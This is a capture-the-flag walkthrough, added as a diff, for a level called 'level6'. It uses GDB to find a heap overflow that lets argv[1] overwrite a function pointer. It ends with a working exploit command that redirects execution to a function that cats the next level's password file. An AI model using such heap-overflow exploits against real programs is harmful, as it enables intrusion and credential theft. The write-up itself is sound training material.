@@ -1,0 +1,30 @@
+# Walkthrough for level6
+
+1. Ran `./level6` with no argument → got a segfault.
+2. Ran `./level6 coucou` → printed `"Nope"`.
+3. Started GDB with `gdb level6`.
+4. Ran `pdisas main` → found two `malloc()` calls (64 bytes for a string
+   buffer, 4 bytes for a function pointer), the function pointer
+   initialized to the address of `m`, `strcpy()` copying `argv[1]` into the
+   64-byte buffer, then the saved function pointer being called directly
+   (`call eax`).
+5. Ran `info function` → found the initial function `m` and an unused
+   function `n`.
+6. Ran `pdisas m` → just calls `puts()` (harmless default).
+7. Ran `pdisas n` → calls `system()` on a string.
+8. Ran `x/s` on that string's address → got `/bin/cat /home/user/level7/.pass`.
+9. Concluded the goal: overwrite the function pointer so the program calls
+   `n` instead of `m`.
+10. Ran GDB with a unique pattern as the argument to find the offset:
+    ```
+    r 'AAAABBBBCCCCDDDDEEEEFFFFGGGGHHHHIIIIJJJJKKKKNNNNMMMMOOOOPPPPQQQQRRRRSSSSTTTTUUUUVVVVWWWWXXXXYYYYzzzz'
+    ```
+    → got `SIGSEGV` with the crash value `0x53535353` ("SSSS").
+11. Ran `./get_offset.py 53` → found the offset is `72`.
+12. Built and ran the final exploit: 72 padding bytes + address of `n`
+    (`0x08048454`, little-endian):
+    ```
+    ./level6 $(python -c 'print "B"*72+"\x54\x84\x04\x08"')
+    ```
+13. The overwritten function pointer causes the program to call `n` instead
+    of `m`, directly printing the `level7` password via `system()`.
